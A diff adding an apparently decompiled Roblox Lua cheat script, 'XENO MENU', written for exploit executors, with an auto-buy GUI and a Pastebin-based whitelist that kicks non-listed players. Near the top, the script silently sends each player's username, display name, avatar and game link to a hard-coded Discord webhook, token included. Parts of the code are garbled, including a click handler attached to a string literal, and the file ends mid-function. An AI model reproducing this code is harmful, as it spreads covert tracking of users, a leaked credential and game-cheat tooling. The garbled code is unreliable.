@@ -1,0 +1,2962 @@
+local userInputService = game:GetService("UserInputService")
+local runService = game:GetService("RunService")
+local coreGui = game:GetService("CoreGui")
+local marketplaceService = game:GetService("MarketplaceService")
+local tweenService = game:GetService("TweenService")
+local replicatedStorage = game:GetService("ReplicatedStorage")
+
+repeat
+  task.wait()
+until game:IsLoaded()
+
+local v13 = game
+local getService = v13.GetService
+local service = getService(v13, "Players")
+
+local v14 = game
+v14:GetService("TweenService")
+
+local v15 = game
+local v16 = v15:GetService("Workspace")
+local currentCamera = v16.CurrentCamera
+local localPlayer = service.LocalPlayer
+local v17
+
+repeat
+  task.wait()
+  local character = localPlayer.Character
+
+  v17 = character
+  v17 = character or localPlayer.CharacterAdded:Wait()
+until v17
+
+local function gsub()
+  local placeId = game.PlaceId
+  local ok, result = pcall(function() return marketplaceService:GetProductInfo(placeId) end)
+
+  if ok and result and result.Name then
+    local name = result.Name
+    return "https://www.roblox.com/games/" .. placeId .. "/" .. name:gsub(" ", "-")
+  end
+
+  return "https://www.roblox.com/games/" .. placeId
+end
+
+local function f3(p2)
+  local ok2, result2 = pcall(function()
+    local v19 = game
+    local v21 = tostring(p2)
+
+    return v19:HttpGet("https://thumbnails.roblox.com/v1/users/avatar-headshot?userIds=" .. v21
+      .. "&size=150x150&format=Png&isCircular=false", true)
+  end)
+
+  if not ok2 or not result2 then
+    return ""
+  end
+
+  return result2:match('"imageUrl":"(https://[^"]+)"') or ""
+end
+
+local function f4(name2, displayName, userId, p3)
+  task.spawn(function()
+    local v23 = f3(userId)
+    local v24 = gsub()
+    local mDYIMP = "Unknown"
+
+    pcall(function() mDYIMP = os.date("%m/%d/%Y %I:%M %p") end)
+    local v25 = p3 and 16777215 or 16711680
+    local v26 = p3 and "Whitelisted" or "Unwhitelisted"
+    local format = string.format
+    local v27 = {
+      Url = "https://discord.com/api/webhooks/1582368542370697216/XEf3e8qsKstDCG1w3Yehq3ETTk2wFhttxv5dTMPP7w1fSF8vUnE4gw0ucEXw2ZWx4cie",
+      Method = "POST",
+      Headers = { ["Content-Type"] = "application/json" },
+      Body = format([[
+{
+  "embeds": [{
+    "title": "[XENO MENU]",
+    "color": %d,
+    "thumbnail": { "url": "%s" },
+    "fields": [
+      { "name": "Username",    "value": "%s", "inline": true  },
+      { "name": "Nickname",  "value": "%s", "inline": true  },
+      { "name": "Date \/ Time","value": "%s", "inline": false },
+      { "name": "Game Link",   "value": "[Click Here](%s)", "inline": false },
+      { "name": "Status",      "value": "%s", "inline": false }
+    ],
+    "footer": { "text": "XENO Executor Logger" }
+  }]
+}
+		]], v25, v23, name2, displayName, mDYIMP, v24, v26),
+    }
+
+    pcall(function()
+      if request then
+        request(v27)
+      elseif http_request then
+        http_request(v27)
+      elseif syn and syn.request then
+        syn.request(v27)
+      end
+    end)
+  end)
+end
+
+local function f5()
+  local result3
+
+  for k = 1, 3 do
+    local ok3, result4 = pcall(function()
+      return game:HttpGet("https://pastebin.com/raw/L2vyCqKD", true)
+    end)
+    local v28 = ok3
+
+    if ok3 then
+      local s = result4 and result4:match("%S")
+      v28 = s
+    end
+
+    if v28 then
+      result3 = result4
+      break
+    end
+
+    task.wait(1)
+  end
+
+  if not result3 then
+    return false
+  end
+
+  local lower = localPlayer.Name:lower()
+  local sS = lower:match("^%s*(.-)%s*$")
+
+  for match in result3:gmatch("[^\r\n]+") do
+    local sS2 = match:match("^%s*(.-)%s*$")
+
+    if sS2 and sS2:lower() == sS then
+      return true
+    end
+  end
+
+  return false
+end
+
+local v29 = f5()
+f4(localPlayer.Name, localPlayer.DisplayName, localPlayer.UserId, v29)
+local xenoKickGui, v30, instance
+
+if not v29 then
+  task.spawn(function()
+    task.wait(5)
+    pcall(function()
+      localPlayer:Kick([[
+PA WHITELIST KA MUNA KAY CYRUS
+https://discord.gg/tHHppE9e4k]])
+    end)
+  end)
+
+  xenoKickGui = Instance.new("ScreenGui")
+  xenoKickGui.Name = "XENOKickGui"
+  xenoKickGui.ResetOnSpawn = false
+  xenoKickGui.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+  xenoKickGui.DisplayOrder = 99999
+
+  local function f6()
+    if gethui then
+      xenoKickGui.Parent = gethui()
+      v30 = true
+    end
+  end
+
+  v30 = false
+
+  if not v30 then
+    pcall(function()
+      xenoKickGui.Parent = coreGui
+      v30 = true
+    end)
+  end
+
+  if not v30 then
+    pcall(function() xenoKickGui.Parent = localPlayer:WaitForChild("PlayerGui") end)
+  end
+
+  local instance2 = Instance.new("Frame", xenoKickGui)
+  instance2.Size = UDim2.new(0, 220, 0, 100)
+  instance2.Position = UDim2.new(0.5, -110, 0.5, -50)
+  instance2.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+  instance2.BorderSizePixel = 0
+
+  Instance.new("UICorner", instance2).CornerRadius = UDim.new(0, 10)
+
+  local instance3 = Instance.new("UIStroke", instance2)
+  instance3.Color = Color3.fromRGB(255, 255, 255)
+  instance3.Thickness = 1
+  instance3.Transparency = 0.4
+
+  local instance4 = Instance.new("TextLabel", instance2)
+  instance4.Size = UDim2.new(1, -20, 0, 30)
+  instance4.Position = UDim2.new(0, 10, 0, 10)
+  instance4.BackgroundTransparency = 1
+  instance4.Text = "FT WHITELIST SYSTEM"
+  instance4.TextColor3 = Color3.fromRGB(255, 255, 255)
+  instance4.Font = Enum.Font.RobotoMono
+  instance4.TextSize = 12
+  instance4.TextXAlignment = Enum.TextXAlignment.Center
+
+  local instance5 = Instance.new("TextLabel", instance2)
+  instance5.Size = UDim2.new(1, -20, 0, 20)
+  instance5.Position = UDim2.new(0, 10, 0, 40)
+  instance5.BackgroundTransparency = 1
+  instance5.Text = "PA WHITELIST KA MUNA PARE"
+  instance5.TextColor3 = Color3.fromRGB(255, 255, 255)
+  instance5.Font = Enum.Font.RobotoMono
+  instance5.TextSize = 12
+  instance5.TextXAlignment = Enum.TextXAlignment.Center
+
+  local instance6 = Instance.new("TextLabel", instance2)
+  instance6.Size = UDim2.new(1, -20, 0, 20)
+  instance6.Position = UDim2.new(0, 10, 0, 60)
+  instance6.BackgroundTransparency = 1
+  instance6.Text = "https://discord.gg/mX7eaCJTC"
+  instance6.TextColor3 = Color3.fromRGB(255, 255, 255)
+  instance6.Font = Enum.Font.RobotoMono
+  instance6.TextSize = 12
+  instance6.TextXAlignment = Enum.TextXAlignment.Center
+
+  instance = Instance.new("TextLabel", instance2)
+  instance.Size = UDim2.new(1, -20, 0, 20)
+  instance.Position = UDim2.new(0, 10, 0, 80)
+  instance.BackgroundTransparency = 1
+  instance.Text = "5"
+  instance.TextColor3 = Color3.fromRGB(255, 255, 255)
+  instance.Font = Enum.Font.RobotoMono
+  instance.TextSize = 12
+  instance.TextXAlignment = Enum.TextXAlignment.Right
+
+  task.spawn(function()
+    for m = 5, 0, -1 do
+      instance.Text = tostring(m)
+      task.wait(1)
+    end
+
+    pcall(function()
+      localPlayer:Kick([[
+PA WHITELIST KA MUNA NI LORMAT
+https://discord.gg/g6CQa2E7n]])
+    end)
+  end)
+  return
+end
+
+local v34 = game
+v34:GetService("ReplicatedStorage")
+
+local v35 = game
+local players = v35:GetService("Players")
+local localPlayer2 = players.LocalPlayer
+local color = Color3.fromRGB(0, 0, 0)
+local color2 = Color3.fromRGB(255, 255, 255)
+local robotoMono = Enum.Font.RobotoMono
+local tweenInfo = TweenInfo.new(0.13, Enum.EasingStyle.Quad, Enum.EasingDirection.Out)
+local new = TweenInfo.new
+local easingStyle = Enum.EasingStyle
+local quad = easingStyle.Quad
+local easingDirection = Enum.EasingDirection
+local v36 = new(0.2, quad, easingDirection.Out)
+
+local function create(p4, p5, p6)
+  tweenService:Create(p4, p6 or tweenInfo, p5):Play()
+end
+
+local function makeFrame(frame, zindex)
+  task.spawn(function()
+    while frame and frame.Parent do
+      local v37 = math
+      local v38 = v37.random(5, 95)
+      local v39 = math
+      local v40 = v39.random(5, 95)
+
+      local dot = Instance.new("Frame")
+      dot.Name = "Dot"
+      dot.Size = UDim2.new(0, 0, 0, 0)
+      dot.AnchorPoint = Vector2.new(0.5, 0.5)
+      dot.Position = UDim2.new(v38 / 100, 0, v40 / 100, 0)
+      dot.BackgroundColor3 = color2
+      dot.BackgroundTransparency = 0.5
+      dot.BorderSizePixel = 0
+      dot.ZIndex = zindex or 1
+      dot.Parent = frame
+
+      Instance.new("UICorner", dot).CornerRadius = UDim.new(1, 0)
+
+      task.spawn(function()
+        local new2 = TweenInfo.new
+        local easingStyle2 = Enum.EasingStyle
+        local back = easingStyle2.Back
+        local easingDirection2 = Enum.EasingDirection
+
+        local create2 = tweenService:Create(dot, new2(0.35, back, easingDirection2.Out), {
+          Size = UDim2.new(0, 4, 0, 4),
+        })
+        create2:Play()
+        create2.Completed:Wait()
+
+        task.wait(0.8)
+        local new3 = TweenInfo.new
+        local easingStyle3 = Enum.EasingStyle
+        local quad2 = easingStyle3.Quad
+        local easingDirection3 = Enum.EasingDirection
+        local v46 = new3(0.3, quad2, easingDirection3.In)
+
+        local create3 = tweenService:Create(dot, v46, { Size = UDim2.new(0, 0, 0, 0) })
+        create3:Play()
+        create3.Completed:Wait()
+
+        pcall(function() dot:Destroy() end)
+      end)
+      task.wait(0.18)
+    end
+  end)
+end
+
+local sound = Instance.new("Sound")
+sound.SoundId = "rbxassetid://129733619657122"
+sound.Volume = 0.8
+
+local v47 = game
+sound.Parent = v47:GetService("SoundService")
+
+local function f7()
+  pcall(function() sound:Play() end)
+end
+
+local flag = false
+
+local xenoNotifGui = Instance.new("ScreenGui")
+xenoNotifGui.Name = "XENONotifGui"
+xenoNotifGui.ResetOnSpawn = false
+xenoNotifGui.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+xenoNotifGui.DisplayOrder = 9999
+xenoNotifGui.Parent = coreGui
+
+local frame2 = Instance.new("Frame")
+frame2.Size = UDim2.new(0, 220, 0, 52)
+frame2.Position = UDim2.new(1, 20, 1, -80)
+frame2.BackgroundColor3 = color
+frame2.BorderSizePixel = 0
+frame2.ZIndex = 10
+frame2.Parent = xenoNotifGui
+
+Instance.new("UICorner", frame2).CornerRadius = UDim.new(0, 10)
+
+local instance7 = Instance.new("UIStroke", frame2)
+instance7.Color = color2
+instance7.Thickness = 1
+instance7.Transparency = 0.6
+
+local instance8 = Instance.new("ImageLabel", frame2)
+instance8.Size = UDim2.new(0, 36, 0, 36)
+instance8.Position = UDim2.new(0, 8, 0.5, -18)
+instance8.BackgroundTransparency = 1
+instance8.Image = "rbxassetid://87873487339631"
+instance8.ZIndex = 11
+
+local instance9 = Instance.new("TextLabel", frame2)
+instance9.Size = UDim2.new(1, -56, 1, 0)
+instance9.Position = UDim2.new(0, 50, 0, 0)
+instance9.BackgroundTransparency = 1
+instance9.Text = ""
+instance9.TextColor3 = color2
+instance9.Font = robotoMono
+instance9.TextSize = 13
+instance9.TextXAlignment = Enum.TextXAlignment.Left
+instance9.ZIndex = 11
+
+local function create4(text2)
+  if flag then
+    return
+  end
+
+  flag = true
+  instance9.Text = text2
+  frame2.Position = UDim2.new(1, 20, 1, -80)
+  local new4 = TweenInfo.new
+  local easingStyle4 = Enum.EasingStyle
+  local quint = easingStyle4.Quint
+
+  tweenService:Create(frame2, new4(0.4, quint, Enum.EasingDirection.Out), {
+    Position = UDim2.new(1, -230, 1, -80),
+  }):Play()
+  task.delay(3, function()
+    local new5 = TweenInfo.new
+    local easingStyle5 = Enum.EasingStyle
+
+    tweenService:Create(
+      frame2, new5(0.35, easingStyle5.Quint, Enum.EasingDirection.In),
+      { Position = UDim2.new(1, 20, 1, -80) }
+    ):Play()
+    task.wait(0.4)
+    flag = false
+  end)
+end
+
+local autoBuyAllGUI = Instance.new("ScreenGui")
+autoBuyAllGUI.Name = "AutoBuyAll_GUI"
+autoBuyAllGUI.ResetOnSpawn = false
+autoBuyAllGUI.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+
+local v51 = game
+autoBuyAllGUI.Parent = v51:GetService("CoreGui")
+
+local frame3 = Instance.new("Frame")
+frame3.Size = UDim2.new(0, 480, 0, 450)
+frame3.Position = UDim2.new(0.5, -240, 0.5, -225)
+frame3.BackgroundTransparency = 1
+frame3.BorderSizePixel = 0
+frame3.Parent = autoBuyAllGUI
+
+local uiScale = Instance.new("UIScale")
+uiScale.Scale = 1
+uiScale.Parent = frame3
+
+local function f8()
+  local viewportSize = currentCamera and currentCamera.ViewportSize or Vector2.new(1920, 1080)
+  local max = math.max
+  local v52 = max(viewportSize.X - 40, 100)
+  local max2 = math.max
+  local v53 = max2(viewportSize.Y - 40, 100)
+  local lowest = math.min(v52 / 480, v53 / 450)
+  local clamped = math.clamp(lowest, 0.35, 1)
+
+  if uiScale.Scale ~= clamped then
+    uiScale.Scale = clamped
+  end
+end
+
+f8()
+
+if currentCamera then
+  currentCamera:GetPropertyChangedSignal("ViewportSize"):Connect(f8)
+end
+
+if v16 then
+  v16:GetPropertyChangedSignal("CurrentCamera"):Connect(function()
+    currentCamera = v16.CurrentCamera
+    f8()
+
+    if currentCamera then
+      local currentCamera2 = currentCamera
+      currentCamera2:GetPropertyChangedSignal("ViewportSize"):Connect(f8)
+    end
+  end)
+end
+
+local frame4 = Instance.new("Frame")
+frame4.Size = UDim2.new(0, 160, 1, 0)
+frame4.Position = UDim2.new(0, 0, 0, 0)
+frame4.BackgroundColor3 = color
+frame4.BorderSizePixel = 0
+frame4.ClipsDescendants = true
+frame4.Parent = frame3
+
+Instance.new("UICorner", frame4).CornerRadius = UDim.new(0, 14)
+
+local instance10 = Instance.new("UIStroke", frame4)
+instance10.Color = color2
+instance10.Thickness = 1
+instance10.Transparency = 0.82
+
+makeFrame(frame4, 1)
+
+local instance11 = Instance.new("ImageLabel", frame3)
+instance11.Size = UDim2.new(0, 110, 0, 113)
+instance11.Position = UDim2.new(0, -38, 0, -41)
+instance11.BackgroundTransparency = 1
+instance11.BorderSizePixel = 0
+instance11.Image = "rbxassetid://140477986420649"
+instance11.ScaleType = Enum.ScaleType.Fit
+instance11.ZIndex = 2
+instance11.Rotation = -43
+
+local instance12 = Instance.new("ImageLabel", frame4)
+instance12.Size = UDim2.new(0, 80, 0, 80)
+instance12.Position = UDim2.new(0.5, -40, 0, 24)
+instance12.BackgroundColor3 = Color3.fromRGB(30, 30, 30)
+instance12.BorderSizePixel = 0
+instance12.ZIndex = 2
+
+Instance.new("UICorner", instance12).CornerRadius = UDim.new(1, 0)
+
+local instance13 = Instance.new("UIStroke", instance12)
+instance13.Color = color2
+instance13.Thickness = 1.5
+
+local function f9()
+  local userId2 = localPlayer2.UserId
+  instance12.Image = players:GetUserThumbnailAsync(
+    userId2, Enum.ThumbnailType.HeadShot, Enum.ThumbnailSize.Size100x100
+  )
+end
+
+instance13.Transparency = 0.6
+
+local instance14 = Instance.new("TextLabel", frame4)
+instance14.Size = UDim2.new(1, -10, 0, 18)
+instance14.Position = UDim2.new(0, 5, 0, 114)
+instance14.BackgroundTransparency = 1
+instance14.Text = localPlayer2.DisplayName
+instance14.TextColor3 = color2
+instance14.Font = robotoMono
+instance14.TextSize = 13
+instance14.TextXAlignment = Enum.TextXAlignment.Center
+instance14.ZIndex = 2
+
+local instance15 = Instance.new("TextLabel", frame4)
+instance15.Size = UDim2.new(1, -10, 0, 14)
+instance15.Position = UDim2.new(0, 5, 0, 134)
+instance15.BackgroundTransparency = 1
+instance15.Text = "@ " .. localPlayer2.Name
+instance15.TextColor3 = color2
+instance15.TextTransparency = 0.45
+instance15.Font = robotoMono
+instance15.TextSize = 10
+instance15.TextXAlignment = Enum.TextXAlignment.Center
+instance15.ZIndex = 2
+
+local instance16 = Instance.new("Frame", frame4)
+instance16.Size = UDim2.new(1, -20, 0, 1)
+instance16.Position = UDim2.new(0, 10, 0, 162)
+instance16.BackgroundColor3 = color2
+instance16.BackgroundTransparency = 0.82
+instance16.BorderSizePixel = 0
+
+local function makeTextLabel(text3, p7)
+  local instance17 = Instance.new("TextLabel", frame4)
+  instance17.Size = UDim2.new(1, -20, 0, 16)
+  instance17.Position = UDim2.new(0, 10, 0, p7)
+  instance17.BackgroundTransparency = 1
+  instance17.Text = text3
+  instance17.TextColor3 = color2
+  instance17.TextTransparency = 0.4
+  instance17.Font = robotoMono
+  instance17.TextSize = 9
+  instance17.TextXAlignment = Enum.TextXAlignment.Center
+  instance17.ZIndex = 2
+end
+
+makeTextLabel("@ lormat", 174)
+makeTextLabel("@ lormat tiktok", 218)
+
+local instance18 = Instance.new("Frame", frame4)
+instance18.Size = UDim2.new(1, -20, 0, 1)
+instance18.Position = UDim2.new(0, 10, 0, 244)
+instance18.BackgroundColor3 = color2
+instance18.BackgroundTransparency = 0.82
+instance18.BorderSizePixel = 0
+
+local instance19 = Instance.new("Frame", frame4)
+instance19.Size = UDim2.new(1, -20, 0, 1)
+instance19.Position = UDim2.new(0, 10, 1, -64)
+instance19.BackgroundColor3 = color2
+instance19.BackgroundTransparency = 1
+instance19.BorderSizePixel = 0
+instance19.ZIndex = 4
+
+local instance20 = Instance.new("ScrollingFrame", frame4)
+instance20.Size = UDim2.new(1, 0, 1, -318)
+instance20.Position = UDim2.new(0, 0, 0, 250)
+instance20.BackgroundTransparency = 1
+instance20.BorderSizePixel = 0
+instance20.ScrollBarThickness = 3
+instance20.ScrollBarImageColor3 = color2
+instance20.AutomaticCanvasSize = Enum.AutomaticSize.Y
+instance20.CanvasSize = UDim2.new(0, 0, 0, 0)
+instance20.ScrollingDirection = Enum.ScrollingDirection.Y
+instance20.ElasticBehavior = Enum.ElasticBehavior.WhenScrollable
+instance20.ZIndex = 3
+
+local instance21 = Instance.new("UIPadding", instance20)
+instance21.PaddingLeft = UDim.new(0, 10)
+instance21.PaddingRight = UDim.new(0, 10)
+instance21.PaddingTop = UDim.new(0, 8)
+instance21.PaddingBottom = UDim.new(0, 8)
+
+local instance22 = Instance.new("UIListLayout", instance20)
+instance22.Padding = UDim.new(0, 6)
+instance22.FillDirection = Enum.FillDirection.Vertical
+instance22.SortOrder = Enum.SortOrder.LayoutOrder
+instance22:GetPropertyChangedSignal("AbsoluteContentSize"):Connect(function()
+  instance20.CanvasSize = UDim2.new(0, 0, 0, instance22.AbsoluteContentSize.Y + 20)
+end)
+
+UDim2.new(0, 10, 0, 8)
+UDim2.new(0, 10, 1, -80)
+
+local flag2 = false
+local list = {}
+
+local function makeImageButton(p8, p9, p10)
+  local instance23 = Instance.new("ImageButton", frame4)
+  instance23.Size = UDim2.new(0, 40, 0, 40)
+  instance23.Position = UDim2.new(0, p9, 0, p10)
+  instance23.BackgroundColor3 = color
+  instance23.BackgroundTransparency = 0.6
+  instance23.BorderSizePixel = 0
+  instance23.Image = "rbxassetid://" .. p8
+  instance23.AutoButtonColor = false
+  instance23.ZIndex = 4
+
+  Instance.new("UICorner", instance23).CornerRadius = UDim.new(0, 10)
+
+  local instance24 = Instance.new("UIStroke", instance23)
+  instance24.Color = color2
+  instance24.Thickness = 1
+  instance24.Transparency = 0.72
+
+  instance23.MouseEnter:Connect(function()
+    create(instance23, { BackgroundTransparency = 0.3 })
+  end)
+  instance23.MouseLeave:Connect(function()
+    create(instance23, { BackgroundTransparency = 0.6 })
+  end)
+
+  return instance23, instance24
+end
+
+local instance25, instance26 = makeImageButton("70573525526341", 36, 258)
+local instance27, instance28 = makeImageButton("109982256018444", 84, 258)
+
+UDim2.new(0, 36, 0, 258)
+
+local frame5 = Instance.new("Frame")
+frame5.Size = UDim2.new(0, 310, 0, 450)
+frame5.Position = UDim2.new(0, 170, 0, 0)
+frame5.BackgroundColor3 = color
+frame5.BorderSizePixel = 0
+frame5.Parent = frame3
+
+Instance.new("UICorner", frame5).CornerRadius = UDim.new(0, 14)
+
+local instance29 = Instance.new("UIStroke", frame5)
+instance29.Color = color2
+instance29.Thickness = 1
+instance29.Transparency = 0.82
+
+makeFrame(frame5, 1)
+
+local frame6 = Instance.new("Frame")
+frame6.Size = UDim2.new(1, 0, 0, 48)
+frame6.BackgroundColor3 = color
+frame6.BorderSizePixel = 0
+frame6.ZIndex = 2
+frame6.Parent = frame5
+
+Instance.new("UICorner", frame6).CornerRadius = UDim.new(0, 14)
+
+local instance30 = Instance.new("Frame", frame6)
+instance30.Size = UDim2.new(1, -24, 0, 1)
+instance30.Position = UDim2.new(0, 12, 1, -1)
+instance30.BackgroundColor3 = color2
+instance30.BackgroundTransparency = 0.86
+instance30.BorderSizePixel = 0
+
+local instance31 = Instance.new("Frame", frame6)
+instance31.Size = UDim2.new(0, 6, 0, 6)
+instance31.Position = UDim2.new(0, 16, 0.5, -3)
+instance31.BackgroundColor3 = color2
+instance31.BorderSizePixel = 0
+instance31.ZIndex = 3
+
+Instance.new("UICorner", instance31).CornerRadius = UDim.new(0, 2)
+local new6 = TweenInfo.new
+local easingStyle6 = Enum.EasingStyle
+local sine = easingStyle6.Sine
+local easingDirection4 = Enum.EasingDirection
+local v57 = new6(0.7, sine, easingDirection4.InOut, -1, true)
+
+tweenService:Create(instance31, v57, { BackgroundTransparency = 0.9 }):Play()
+
+local instance32 = Instance.new("TextLabel", frame6)
+instance32.Size = UDim2.new(1, -110, 0, 16)
+instance32.Position = UDim2.new(0, 30, 0, 9)
+instance32.BackgroundTransparency = 1
+instance32.Text = "XENO MENU"
+instance32.TextColor3 = color2
+instance32.Font = robotoMono
+instance32.TextSize = 12
+instance32.TextXAlignment = Enum.TextXAlignment.Left
+instance32.ZIndex = 3
+
+local instance33 = Instance.new("TextLabel", frame6)
+instance33.Size = UDim2.new(1, -110, 0, 12)
+instance33.Position = UDim2.new(0, 30, 0, 27)
+instance33.BackgroundTransparency = 1
+instance33.Text = "coded by @ LORMAT"
+instance33.TextColor3 = color2
+instance33.TextTransparency = 0.58
+instance33.Font = robotoMono
+instance33.TextSize = 9
+instance33.TextXAlignment = Enum.TextXAlignment.Left
+instance33.ZIndex = 3
+
+local function makeTextButton(text4, p11)
+  local instance34 = Instance.new("TextButton", frame6)
+  instance34.Size = UDim2.new(0, 26, 0, 26)
+  instance34.Position = UDim2.new(1, p11, 0.5, -13)
+  instance34.BackgroundColor3 = color
+  instance34.BackgroundTransparency = 1
+  instance34.BorderSizePixel = 0
+  instance34.Text = text4
+  instance34.TextColor3 = color2
+  instance34.Font = robotoMono
+  instance34.TextSize = 11
+  instance34.AutoButtonColor = false
+  instance34.ZIndex = 5
+
+  Instance.new("UICorner", instance34).CornerRadius = UDim.new(0, 7)
+
+  local instance35 = Instance.new("UIStroke", instance34)
+  instance35.Color = color2
+  instance35.Thickness = 1
+  instance35.Transparency = 0.82
+
+  instance34.MouseEnter:Connect(
+    function() create(instance34, { BackgroundTransparency = 0 }) end
+  )
+  instance34.MouseLeave:Connect(
+    function() create(instance34, { BackgroundTransparency = 1 }) end
+  )
+  instance34.MouseButton1Down:Connect(function()
+    create(instance34, {
+      Size = UDim2.new(0, 22, 0, 22),
+      Position = UDim2.new(1, p11 + 2, 0.5, -11),
+    })
+  end)
+  instance34.MouseButton1Up:Connect(function()
+    create(instance34, {
+      Size = UDim2.new(0, 26, 0, 26),
+      Position = UDim2.new(1, p11, 0.5, -13),
+    })
+  end)
+
+  return instance34
+end
+
+local textButton2 = makeTextButton("-", -70)
+
+;("n").MouseButton1Click:Connect(function()
+  f7()
+  autoBuyAllGUI:Destroy()
+  xenoNotifGui:Destroy()
+end)
+local flag3 = false
+textButton2.MouseButton1Click:Connect(function()
+  f7()
+  flag3 = not flag3
+
+  if flag3 then
+    create(frame5, { Size = UDim2.new(0, 310, 0, 48) }, v36)
+    create(frame4, { Size = UDim2.new(0, 160, 0, 48) }, v36)
+  else
+    create(frame5, { Size = UDim2.new(0, 310, 0, 450) }, v36)
+    create(frame4, { Size = UDim2.new(0, 160, 0, 450) }, v36)
+  end
+end)
+local list2 = {}
+
+local function makeTextButton2(p12, text5, text6, p13, p14, p15)
+  p12.order = p12.order + 1
+
+  local instance36 = Instance.new("Frame", p12.scroll)
+  instance36.Size = UDim2.new(1, 0, 0, text6 and 52 or 46)
+  instance36.BackgroundColor3 = color
+  instance36.BorderSizePixel = 0
+  instance36.LayoutOrder = p12.order
+
+  Instance.new("UICorner", instance36).CornerRadius = UDim.new(0, 10)
+
+  local instance37 = Instance.new("UIStroke", instance36)
+  instance37.Color = color2
+  instance37.Thickness = 1
+  instance37.Transparency = 0.88
+
+  local instance38 = Instance.new("TextLabel", instance36)
+  instance38.Size = UDim2.new(1, -70, 0, 18)
+  instance38.Position = UDim2.new(0, 14, 0, text6 and 8 or 14)
+  instance38.BackgroundTransparency = 1
+  instance38.Text = text5
+  instance38.TextColor3 = color2
+  instance38.Font = robotoMono
+  instance38.TextSize = 12
+  instance38.TextXAlignment = Enum.TextXAlignment.Left
+
+  if text6 then
+    local instance39 = Instance.new("TextLabel", instance36)
+    instance39.Size = UDim2.new(1, -70, 0, 14)
+    instance39.Position = UDim2.new(0, 14, 0, 28)
+    instance39.BackgroundTransparency = 1
+    instance39.Text = text6
+    instance39.TextColor3 = color2
+    instance39.TextTransparency = 0.55
+    instance39.Font = robotoMono
+    instance39.TextSize = 9
+    instance39.TextXAlignment = Enum.TextXAlignment.Left
+  end
+
+  local instance40 = Instance.new("Frame", instance36)
+  instance40.Size = UDim2.new(0, 42, 0, 22)
+  instance40.Position = UDim2.new(1, -56, 0.5, -11)
+  instance40.BackgroundColor3 = color
+  instance40.BorderSizePixel = 0
+
+  Instance.new("UICorner", instance40).CornerRadius = UDim.new(0, 11)
+
+  local instance41 = Instance.new("UIStroke", instance40)
+  instance41.Color = color2
+  instance41.Thickness = 1
+  instance41.Transparency = 0.72
+
+  local instance42 = Instance.new("Frame", instance40)
+  instance42.Size = UDim2.new(0, 14, 0, 14)
+  instance42.Position = UDim2.new(0, 4, 0.5, -7)
+  instance42.BackgroundColor3 = color2
+  instance42.BackgroundTransparency = 0.72
+  instance42.BorderSizePixel = 0
+
+  Instance.new("UICorner", instance42).CornerRadius = UDim.new(0, 7)
+
+  local instance43 = Instance.new("TextButton", instance36)
+  instance43.Size = UDim2.new(1, 0, 1, 0)
+  instance43.BackgroundTransparency = 1
+  instance43.Text = ""
+  instance43.ZIndex = 3
+
+  local flag4 = false
+  local tweenInfo2 = TweenInfo.new(0.35, Enum.EasingStyle.Quart, Enum.EasingDirection.Out)
+  local tweenInfo3 = TweenInfo.new(0.55, Enum.EasingStyle.Quart, Enum.EasingDirection.InOut)
+  local tweenInfo4 = TweenInfo.new(0.3, Enum.EasingStyle.Quad, Enum.EasingDirection.Out)
+  local tweenInfo5 = TweenInfo.new(0.5, Enum.EasingStyle.Quad, Enum.EasingDirection.InOut)
+
+  instance43.MouseButton1Click:Connect(function()
+    if flag4 then
+      return
+    end
+
+    flag4 = true
+    f7()
+    local udim = UDim2.new(1, -18, 0.5, -7)
+
+    tweenService:Create(instance42, tweenInfo2, {
+      Position = udim,
+      BackgroundTransparency = 0,
+    }):Play()
+    tweenService:Create(instance41, tweenInfo4, { Transparency = 0.3 }):Play()
+    tweenService:Create(instance37, tweenInfo4, { Transparency = 0.6 }):Play()
+
+    if p15 then
+      create4(p15)
+    end
+
+    task.wait(0.35)
+    local udim2 = UDim2.new(0, 4, 0.5, -7)
+
+    tweenService:Create(instance42, tweenInfo3, {
+      Position = udim2,
+      BackgroundTransparency = 0.72,
+    }):Play()
+    tweenService:Create(instance41, tweenInfo5, { Transparency = 0.72 }):Play()
+    tweenService:Create(instance37, tweenInfo5, { Transparency = 0.88 }):Play()
+
+    task.wait(0.6)
+    flag4 = false
+  end)
+end
+
+local function f10(text7)
+  for _, value in ipairs(list2) do
+    if value.scroll and value.scroll.Parent then
+      value.scroll.Visible = value.name == text7
+    end
+  end
+
+  instance32.Text = text7:upper() .. " MENU"
+end
+
+local function makeTextLabel2(p16, text8)
+  p16.order = p16.order + 1
+
+  local instance44 = Instance.new("Frame", p16.scroll)
+  instance44.Size = UDim2.new(1, 0, 0, 22)
+  instance44.BackgroundTransparency = 1
+  instance44.LayoutOrder = p16.order
+
+  local instance45 = Instance.new("Frame", instance44)
+  instance45.Size = UDim2.new(0, 4, 0, 4)
+  instance45.Position = UDim2.new(0, 0, 0.5, -2)
+  instance45.BackgroundColor3 = color2
+  instance45.BorderSizePixel = 0
+
+  Instance.new("UICorner", instance45).CornerRadius = UDim.new(0, 2)
+
+  local instance46 = Instance.new("TextLabel", instance44)
+  instance46.Size = UDim2.new(1, -12, 1, 0)
+  instance46.Position = UDim2.new(0, 11, 0, 0)
+  instance46.BackgroundTransparency = 1
+  instance46.Text = string.upper(text8)
+  instance46.TextColor3 = color2
+  instance46.Font = robotoMono
+  instance46.TextSize = 10
+  instance46.TextXAlignment = Enum.TextXAlignment.Left
+
+  local instance47 = Instance.new("Frame", instance44)
+  instance47.Size = UDim2.new(1, 0, 0, 1)
+  instance47.Position = UDim2.new(0, 0, 1, -1)
+  instance47.BackgroundColor3 = color2
+  instance47.BackgroundTransparency = 0.86
+  instance47.BorderSizePixel = 0
+end
+
+local function makeTextLabel3(p17, text9, placeholderText, text10)
+  p17.order = p17.order + 1
+
+  local instance48 = Instance.new("Frame", p17.scroll)
+  instance48.Size = UDim2.new(1, 0, 0, 46)
+  instance48.BackgroundColor3 = color
+  instance48.BorderSizePixel = 0
+  instance48.LayoutOrder = p17.order
+
+  Instance.new("UICorner", instance48).CornerRadius = UDim.new(0, 10)
+
+  local instance49 = Instance.new("UIStroke", instance48)
+  instance49.Color = color2
+  instance49.Thickness = 1
+  instance49.Transparency = 0.88
+
+  local instance50 = Instance.new("TextLabel", instance48)
+  instance50.Size = UDim2.new(0.42, 0, 1, 0)
+  instance50.Position = UDim2.new(0, 14, 0, 0)
+  instance50.BackgroundTransparency = 1
+  instance50.Text = text9
+  instance50.TextColor3 = color2
